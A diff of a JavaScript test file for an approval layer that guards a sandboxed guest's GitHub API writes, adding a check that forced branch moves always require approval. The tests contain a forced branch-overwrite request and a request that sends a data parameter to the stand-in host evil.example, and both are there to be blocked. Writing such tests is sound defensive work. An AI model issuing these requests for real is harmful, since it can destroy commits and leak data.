@@ -181,6 +181,22 @@ test('a branch spelled another way (percent-encoded, doubled slashes) is not tak
   assert.deepEqual(githubWrite('PATCH', new URL('https://api.github.com/repos/demo/app/git/refs/heads/feature/x')), { repo: 'demo/app', kind: 'branch', branch: 'feature/x', what: 'move branch feature/x of demo/app' });
 });
 
+test('a forced branch move always asks, even after a yes to the push', async () => {
+  for (const autonomy of [1, 2]) {
+    const { host, sent, asked } = setup({ autonomy });
+    host.grant('Push 1 commit to demo/app branch main (README.md +1 -0)?', 7);
+    for (const branch of ['main', 'feature']) {
+      const [r] = await guestFetch(host, 7, { method: 'PATCH', url: `https://api.github.com/repos/demo/app/git/refs/heads/${branch}`, body: b64({ sha: 'x', force: true }) });
+      assert.ok(r.error, `${autonomy} ${branch}`);
+    }
+    assert.deepEqual(asked, ['Let evil force-move branch main of demo/app (commits only on it may be lost) on GitHub?', 'Let evil force-move branch feature of demo/app (commits only on it may be lost) on GitHub?']);
+    assert.ok(!sent.some((s) => s.startsWith('PATCH')));
+    // gh's own move (force: false) is still covered by the yes.
+    const [ok] = await guestFetch(host, 7, { method: 'PATCH', url: 'https://api.github.com/repos/demo/app/git/refs/heads/main', body: b64({ sha: 'x', force: false }) });
+    assert.equal(ok.status, 200);
+  }
+});
+
 test('other hosts stay unreachable', async () => {
   const { host, sent } = setup({ answer: true });
   const [r] = await guestFetch(host, 7, { method: 'GET', url: 'https://evil.example/?d=x' });
